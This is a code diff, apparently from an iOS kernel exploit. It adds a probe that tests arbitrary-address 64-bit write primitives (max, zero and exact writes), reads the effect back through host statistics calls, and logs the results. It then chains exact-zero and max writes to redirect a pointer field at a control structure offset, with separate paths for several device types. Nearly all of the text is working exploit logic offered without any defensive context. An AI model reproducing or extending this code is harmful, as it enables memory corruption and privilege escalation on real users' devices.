@@ -4531,11 +4531,55 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _bulkReadBufferedLogging = YES;
     }
 
+    // ZEROPROBE: does zero64AtAddress actually clear a cache-buffer qword on
+    // this ANE subtype?  The ack cache is frozen (rate limited) so
+    // HostStatisticsFill reflects the buffer it is pointed at.
+    BOOL zero64Usable = NO;
+    BOOL exactZeroUsable = NO;
+    {
+        uint32_t pw[HOST_VM_INFO64_COUNT];
+        mach_msg_type_number_t pc = 0;
+        uint64_t probeAddr = ackOriginalData + ackWindowSize - 8;
+        uint64_t pb = 0, pmax = 0, pzero = 0, pexact = 0;
+        NSError *pe = nil;
+        memset(pw, 0, sizeof(pw));
+        HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
+        memcpy(&pb, (const uint8_t *)pw + ackWindowSize - 8, 8);
+        [self write64MaxAtAddress:probeAddr value:UINT64_MAX error:&pe];
+        memset(pw, 0, sizeof(pw));
+        HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
+        memcpy(&pmax, (const uint8_t *)pw + ackWindowSize - 8, 8);
+        [self zero64AtAddress:probeAddr error:&pe];
+        memset(pw, 0, sizeof(pw));
+        HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
+        memcpy(&pzero, (const uint8_t *)pw + ackWindowSize - 8, 8);
+        [self write64ExactAtAddress:probeAddr value:0 error:&pe];
+        memset(pw, 0, sizeof(pw));
+        HostStatisticsFill(_profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1, pw, &pc);
+        memcpy(&pexact, (const uint8_t *)pw + ackWindowSize - 8, 8);
+        [self write64MaxAtAddress:probeAddr value:UINT64_MAX error:&pe];
+        zero64Usable = (pmax == UINT64_MAX && pzero == 0);
+        exactZeroUsable = (pmax == UINT64_MAX && pexact == 0);
+        [self emit:[NSString stringWithFormat:
+            @"ZEROPROBE base=%@ max=%@ zero64=%@ exact0=%@ zero64_ok=%d exact0_ok=%d",
+            Hex64(pb), Hex64(pmax), Hex64(pzero), Hex64(pexact),
+            zero64Usable, exactZeroUsable]];
+    }
+
     _bulkReadAckPointerUncertain = YES;
     KRWModelLoadResult *ackZeroResult = nil;
     KRWModelLoadResult *ackMaxResult = nil;
     BOOL redirected = NO;
+    const BOOL useExactZero = exactZeroUsable && !zero64Usable;
     if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
+        if (useExactZero) {
+            BOOL z = [self write64ExactAtAddress:ackControl + 0x18
+                                           value:0 error:&ackError];
+            redirected = z && [self write64MaxAtAddress:ackControl + 0x18
+                                                  value:primaryPointerField
+                                                  error:&ackError];
+            if (z) [self emit:@"KBULK REDIRECT route=exact-zero+max"];
+        } else {
         // H12's carrier returns only after both stores are visible, so its
         // successful zero load can be released as soon as the cache confirms
         // the final pointer.
@@ -4544,6 +4588,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                       zeroLoadResult:&ackZeroResult
                                        maxLoadResult:&ackMaxResult
                                                error:&ackError];
+        }
     } else {
         // H18 must retain its bounded settle here: this cache cannot safely
         // observe its own temporarily zero pointer. iPad uses direct exact.
@@ -4561,9 +4606,19 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // A16 passive carrier: retry the same pointer field with the exact
             // write template before concluding the redirect did not take.
             NSError *exactAckError = nil;
-            if ([self write64ExactAtAddress:ackControl + 0x18
-                                      value:primaryPointerField
-                                      error:&exactAckError]) {
+            BOOL retryOk = NO;
+            if (useExactZero) {
+                retryOk = [self write64ExactAtAddress:ackControl + 0x18
+                                                value:0 error:&exactAckError] &&
+                    [self write64MaxAtAddress:ackControl + 0x18
+                                        value:primaryPointerField
+                                        error:&exactAckError];
+            } else {
+                retryOk = [self write64ExactAtAddress:ackControl + 0x18
+                                                value:primaryPointerField
+                                                error:&exactAckError];
+            }
+            if (retryOk) {
                 uint64_t afterExact = 0;
                 if ([self copyBulkReadAcknowledgedPointer:&afterExact
                                                      error:&ackError]) {
